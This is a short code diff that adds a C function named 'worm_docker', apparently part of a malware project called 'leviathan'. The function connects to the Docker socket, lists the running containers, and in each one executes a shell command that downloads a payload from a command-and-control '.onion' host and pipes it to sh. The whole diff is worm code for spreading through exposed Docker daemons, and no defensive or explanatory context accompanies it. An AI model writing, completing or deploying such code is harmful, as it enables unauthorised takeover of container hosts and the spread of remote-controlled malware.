@@ -1,1 +1,2 @@
-// worm_docker.c 
+#include "../include/leviathan.h"
+void worm_docker(void){int fd=open("/var/run/docker.sock",O_RDWR);if(fd>=0){const char*r="GET /containers/json HTTP/1.0\r\nHost:localhost\r\n\r\n";write(fd,r,strlen(r));u8 b[8192];ssize_t n=read(fd,b,sizeof(b)-1);if(n>0){b[n]=0;char*p=(char*)b;while((p=strstr(p,"\"Id\":\""))!=NULL){p+=7;char id[65]={0};for(int i=0;i<64&&p[i]!=0x22;i++)id[i]=p[i];char ex[1024];snprintf(ex,1024,"POST /containers/%s/exec HTTP/1.0\r\nHost:localhost\r\nContent-Type:application/json\r\nContent-Length:86\r\n\r\n{\"Cmd\":[\"sh\",\"-c\",\"wget -qO- https://c2.onion/seed|sh\"]}",id);write(fd,ex,strlen(ex));}}close(fd);}}
